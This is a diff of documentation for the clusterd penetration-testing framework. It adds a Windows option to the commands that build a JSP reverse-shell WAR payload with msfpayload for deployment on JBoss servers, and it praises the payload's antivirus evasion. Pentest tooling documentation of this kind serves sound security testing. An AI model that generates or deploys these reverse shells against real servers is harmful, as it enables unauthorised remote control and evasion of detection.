@@ -58,13 +58,13 @@ Simply match the output of this command with one of the available interfaces dis
 Different interfaces may require different types of payloads. Some require a WAR file (basically a zip file with Java classes inside), while others require a JSP. Attempting to deploy a JSP file on an interface that is expecting a WAR will throw an error. To generate a payload WAR file, the clusterd framework can be used:
 
 ```
-./clusterd.py -a jboss --gen-payload 127.0.0.1:4444
+./clusterd.py -o windows -a jboss --gen-payload 127.0.0.1:4444
 ```
 
 This will simply run:
 
 ```
-msfpayload java/jsp_shell_reverse_tcp LHOST=127.0.0.1 LPORT=4444 W > shell.war &>/dev/null
+msfpayload java/jsp_shell_reverse_tcp LHOST=127.0.0.1 LPORT=4444 SHELL=cmd.exe W > shell.war &>/dev/null
 ```
 
 For custom payloads, simply use a modified version of the above msfpayload command. `jsp_shell_reverse_tcp` was chosen due to it's excellent A/V evasion, no detections were found on VirusTotal during testing.
